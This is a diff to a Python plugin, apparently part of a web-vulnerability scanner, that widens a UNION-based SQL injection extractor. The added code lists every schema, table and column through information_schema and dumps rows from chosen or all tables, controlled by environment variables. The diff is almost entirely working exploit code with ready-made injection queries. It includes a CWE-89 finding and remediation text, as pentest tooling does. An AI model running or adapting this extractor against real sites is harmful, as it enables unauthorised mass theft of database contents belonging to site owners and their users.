@@ -2,21 +2,24 @@
 
 The value is replaced before injecting. Keeping the original one leaves the real
 row on the page, and that row hides the UNION row; a negative number matches
-nothing, so only the injected row renders. The baseline is therefore the same
-page with the replacement value and no quote, not the untouched page.
+nothing, so only the injected row renders.
 
-Responses are compared by content similarity, never by byte length. A quote must
-move the page away from that baseline and a comment must bring it back.
+Responses are compared by content similarity, never by byte length.
 
-Every expression that carries its own FROM is wrapped in parentheses, because
-FROM belongs to the SELECT and not to CONCAT. Each read is traced with its length
-so an empty result can be told apart from an unreachable one.
+Four scopes, picked by environment:
+  XHG_SQLI_TABLE  dump only these; "tabel", "skema.tabel", optional ":kolom,kolom"
+  XHG_SQLI_LIST   list schemas, tables and columns only, no rows
+  XHG_SQLI_ALL    walk every schema, capped
+  (none)          current schema, twelve tables
+XHG_SQLI_ROWS sets the row count per table.
 
-Every exit writes a trace to sqli-break.txt.
+Every expression carrying its own FROM is wrapped in parentheses, because FROM
+belongs to the SELECT and not to CONCAT.
 """
 
 from __future__ import annotations
 
+import os
 import re
 from difflib import SequenceMatcher
 from pathlib import Path
@@ -30,6 +33,11 @@ MAX_PARAMS = 10
 MAX_COLUMNS = 30
 MAX_TABLES = 12
 MAX_ROWS = 5
+MAX_SCHEMAS = 20
+MAX_TABLES_ALL = 250
+MAX_COLUMNS_ALL = 60
+MAX_ROWS_ALL = 3
+MAX_COLUMNS_PICK = 20
 
 COMMENTS = ("-- -", "#", "/* - */")
 FILLERS = ("-9603", "0")
@@ -54,6 +62,48 @@ MARKERS = (
 SPACE = " "
 SEP = "~"
 FLAG = "ABC"
+
+
+def _env(name: str, default: str = "") -> str:
+    return (os.environ.get(name) or default).strip()
+
+
+def _all_mode() -> bool:
+    return bool(_env("XHG_SQLI_ALL"))
+
+
+def _list_mode() -> bool:
+    return bool(_env("XHG_SQLI_LIST"))
+
+
+def _row_limit() -> int:
+    raw = _env("XHG_SQLI_ROWS")
+    if raw.isdigit():
+        return max(0, min(int(raw), 200))
+    return MAX_ROWS if not _all_mode() else MAX_ROWS_ALL
+
+
+def _wanted():
+    """Parse XHG_SQLI_TABLE into (schema, table, columns) tuples."""
+    raw = _env("XHG_SQLI_TABLE")
+    if not raw:
+        return []
+    out = []
+    for chunk in raw.split(";"):
+        chunk = chunk.strip()
+        if not chunk:
+            continue
+        columns = None
+        if ":" in chunk:
+            chunk, _, tail = chunk.partition(":")
+            columns = [item.strip() for item in tail.split(",") if item.strip()]
+        schema = ""
+        table = chunk.strip()
+        if "." in table:
+            schema, _, table = table.partition(".")
+        if table:
+            out.append((schema.strip(), table.strip(), columns))
+    return out
 
 
 def _marker(text: str) -> str:
@@ -110,6 +160,10 @@ def _value(url: str, name: str) -> str:
     return ""
 
 
+def _hex(text: str) -> str:
+    return "0x" + text.encode().hex()
+
+
 def _extract(text: str):
     found = re.findall(re.escape(SEP) + "([^" + re.escape(SEP) + "]*)" + re.escape(SEP), text)
     return [item.strip() for item in found if item.strip()]
@@ -136,7 +190,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.8.0"
+    version = "2.0.0"
     order = 42
     needs = ("crawl",)
 
@@ -222,7 +276,7 @@ class SqliDump(PocPlugin):
                                 + " no comment healed")
         return None
 
-    # -- extraction ------------------------------------------------------ #
+    # -- pengambilan ----------------------------------------------------- #
 
     def _union(self, url: str, name: str, value: str, quote_char: str,
                select: str, comment: str) -> str:
@@ -232,8 +286,7 @@ class SqliDump(PocPlugin):
 
     def _columns(self, ctx: PocContext, url: str, name: str, value: str,
                  quote_char: str, comment: str, diag: list) -> int:
-        cell = (f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},"
-                f"0x{SEP.encode().hex()})")
+        cell = f"CONCAT(0x{SEP.encode().hex()},{_hex(FLAG)},0x{SEP.encode().hex()})"
         for count in range(1, MAX_COLUMNS + 1):
             cells = [cell] * count
             probe = ctx.http.get(self._union(url, name, value, quote_char,
@@ -248,8 +301,7 @@ class SqliDump(PocPlugin):
 
     def _text_column(self, ctx: PocContext, url: str, name: str, value: str,
                      quote_char: str, width: int, comment: str) -> int:
-        cell = (f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},"
-                f"0x{SEP.encode().hex()})")
+        cell = f"CONCAT(0x{SEP.encode().hex()},{_hex(FLAG)},0x{SEP.encode().hex()})"
         for index in range(width):
             cells = ["NULL"] * width
             cells[index] = cell
@@ -273,6 +325,89 @@ class SqliDump(PocPlugin):
             return ""
         values = _extract(probe.text)
         return values[0] if values else ""
+
+    # -- daftar isi ------------------------------------------------------ #
+
+    def _list(self, read, query: str):
+        return [item for item in read(query).split(",") if item.strip()]
+
+    def _tables_of(self, read, schema: str):
+        return self._list(
+            read, "(SELECT GROUP_CONCAT(TABLE_NAME SEPARATOR 0x2c) FROM "
+                  "information_schema.TABLES WHERE TABLE_SCHEMA="
+                  f"{_hex(schema)})")
+
+    def _columns_of(self, read, schema: str, table: str):
+        return self._list(
+            read, "(SELECT GROUP_CONCAT(COLUMN_NAME SEPARATOR 0x2c) FROM "
+                  "information_schema.COLUMNS WHERE TABLE_SCHEMA="
+                  f"{_hex(schema)} AND TABLE_NAME={_hex(table)})")
+
+    def _rows(self, read, schema: str, table: str, columns: list,
+              limit: int) -> list:
+        lines = []
+        picked = columns[:4]
+        if not picked or limit <= 0:
+            return lines
+        for offset in range(limit):
+            row = read("(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
+                       f"`{schema}`.`{table}` LIMIT {offset},1)")
+            if not row:
+                break
+            lines.append("  " + row)
+        return lines
+
+    def _walk_selected(self, read, report: list, wanted: list, schema: str) -> None:
+        for want_schema, table, columns in wanted:
+            target_schema = want_schema or schema
+            cols = columns or self._columns_of(read, target_schema, table)
+            if not cols:
+                report.append(f"[{target_schema}.{table}] tidak ditemukan")
+                continue
+            cols = cols[:MAX_COLUMNS_PICK]
+            report.append(f"[{target_schema}.{table}] {', '.join(cols)}")
+            report.extend(self._rows(read, target_schema, table, cols,
+                                     _row_limit()))
+            report.append("")
+
+    def _walk_list(self, read, report: list, schema: str) -> None:
+        schemas = ([schema] if not _all_mode() else
+                   self._list(read, "(SELECT GROUP_CONCAT(SCHEMA_NAME SEPARATOR "
+                                     "0x2c) FROM information_schema.SCHEMATA)"
+                   )[:MAX_SCHEMAS])
+        for item in schemas:
+            report.append(f"=== {item} ===")
+            for table in self._tables_of(read, item):
+                cols = self._columns_of(read, item, table)
+                report.append(f"[{item}.{table}] {', '.join(cols[:MAX_COLUMNS_ALL])}")
+            report.append("")
+
+    def _walk_current(self, read, report: list, schema: str) -> None:
+        for table in self._tables_of(read, schema)[:MAX_TABLES]:
+            cols = self._columns_of(read, schema, table)
+            report.append(f"[{table}] {', '.join(cols)}")
+            report.extend(self._rows(read, schema, table, cols, _row_limit()))
+            report.append("")
+
+    def _walk_all(self, read, report: list) -> None:
+        schemas = self._list(
+            read, "(SELECT GROUP_CONCAT(SCHEMA_NAME SEPARATOR 0x2c) FROM "
+                  "information_schema.SCHEMATA)")[:MAX_SCHEMAS]
+        budget = MAX_TABLES_ALL
+        for item in schemas:
+            report.append(f"=== {item} ===")
+            for table in self._tables_of(read, item):
+                if budget <= 0:
+                    report.append("  ...batas tabel tercapai")
+                    break
+                budget -= 1
+                cols = self._columns_of(read, item, table)
+                report.append(f"[{item}.{table}] "
+                              + ", ".join(cols[:MAX_COLUMNS_ALL]))
+                report.extend(self._rows(read, item, table, cols, _row_limit()))
+            report.append("")
+
+    # -- eksekusi -------------------------------------------------------- #
 
     def _exploit(self, ctx: PocContext, url: str, name: str, quote_char: str,
                  ref, mode: str, comment: str, value: str, diag: list) -> None:
@@ -318,37 +453,33 @@ class SqliDump(PocPlugin):
 
         version = read("@@version") or read("VERSION()")
         schema = read("DATABASE()")
-        user = read("USER()") or read("CURRENT_USER()")
-        tables_raw = read(
-            "(SELECT GROUP_CONCAT(TABLE_NAME SEPARATOR 0x2c) FROM "
-            "information_schema.TABLES WHERE TABLE_SCHEMA=DATABASE())")
-        tables = [item for item in tables_raw.split(",") if item.strip()][:MAX_TABLES]
+        user = (read("USER()") or read("CURRENT_USER()")
+                or read("SUBSTRING_INDEX(USER(),0x40,1)"))
+
+        scope = "current"
+        if _wanted():
+            scope = "pilihan"
+        elif _list_mode():
+            scope = "daftar"
+        elif _all_mode():
+            scope = "all"
 
         report = [f"parameter : {name}", f"filler    : {value}",
                   f"quote     : {quote_char or 'none'}", f"comment   : {comment}",
                   f"signal    : {mode}", f"columns   : {width}",
                   f"text col  : {index}", f"version   : {version}",
                   f"database  : {schema}", f"user      : {user}",
-                  f"tables    : {', '.join(tables)}", ""]
+                  f"scope     : {scope}", f"rows      : {_row_limit()}", ""]
 
-        for table in tables[:3]:
-            columns_raw = read(
-                "(SELECT GROUP_CONCAT(COLUMN_NAME SEPARATOR 0x2c) FROM "
-                "information_schema.COLUMNS WHERE TABLE_SCHEMA=DATABASE() "
-                f"AND TABLE_NAME=0x{table.encode().hex()})")
-            columns = [item for item in columns_raw.split(",") if item.strip()]
-            report.append(f"[{table}] {', '.join(columns)}")
-            if not columns:
-                continue
-            picked = columns[:4]
-            for offset in range(MAX_ROWS):
-                row = read(
-                    "(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
-                    f"`{table}` LIMIT {offset},1)")
-                if not row:
-                    break
-                report.append(f"  {row}")
-            report.append("")
+        wanted = _wanted()
+        if wanted:
+            self._walk_selected(read, report, wanted, schema)
+        elif _list_mode():
+            self._walk_list(read, report, schema)
+        elif _all_mode():
+            self._walk_all(read, report)
+        else:
+            self._walk_current(read, report, schema)
 
         body = "\n".join(report)
         _artifact(ctx, "sqli-dump.txt", body)
@@ -365,7 +496,7 @@ class SqliDump(PocPlugin):
                         f"A UNION ALL with {width} column(s) renders, and column "
                         f"{index} returns text, so the result set is readable.",
             impact=f"Backend {version or 'database'} as {user or 'the app user'}, "
-                   f"schema {schema or '?'}, {len(tables)} table(s) listed.",
+                   f"schema {schema or '?'}, scope {scope}.",
             remediation="Use prepared statements for every parameter and drop "
                         "the driver error output from production responses.",
             cwe="CWE-89", owasp="A03:2021", tags=["sqli", "union", "extraction"])
